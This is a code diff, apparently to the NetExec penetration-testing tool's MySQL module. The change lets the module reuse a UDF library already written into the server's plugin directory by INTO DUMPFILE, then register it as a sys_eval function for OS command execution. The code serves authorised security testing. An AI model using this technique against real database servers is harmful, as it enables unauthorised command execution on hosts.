@@ -1,8 +1,11 @@
 import os
 
+from pymysql.err import OperationalError
+
 from nxc.paths import DATA_PATH
 
 UDF_DATA_DIR = os.path.join(DATA_PATH, "mysql_udf")
+ER_FILE_EXISTS = 1086  # https://dev.mysql.com/doc/mysql-errors/8.4/en/server-error-reference.html#error_er_file_exists
 
 
 def oneline(e):
@@ -68,7 +71,13 @@ class MySQLEXEC:
         try:
             with self.conn.cursor() as cur:
                 # INTO DUMPFILE takes a literal path, so it is escaped into the statement rather than bound
-                cur.execute(f"SELECT UNHEX(%s) INTO DUMPFILE {self.conn.escape(target)}", (data.hex(),))
+                try:
+                    cur.execute(f"SELECT UNHEX(%s) INTO DUMPFILE {self.conn.escape(target)}", (data.hex(),))
+                except OperationalError as e:
+                    # INTO DUMPFILE never overwrites, so a library left in plugin_dir by a previous run is reused rather than treated as a failure
+                    if not (e.args and e.args[0] == ER_FILE_EXISTS):
+                        raise
+                    self.logger.debug(f"UDF library already present at {target}, reusing it")
                 self.library_path = target
                 cur.execute("DROP FUNCTION IF EXISTS sys_eval")
                 cur.execute(f"CREATE FUNCTION sys_eval RETURNS STRING SONAME {self.conn.escape(soname)}")
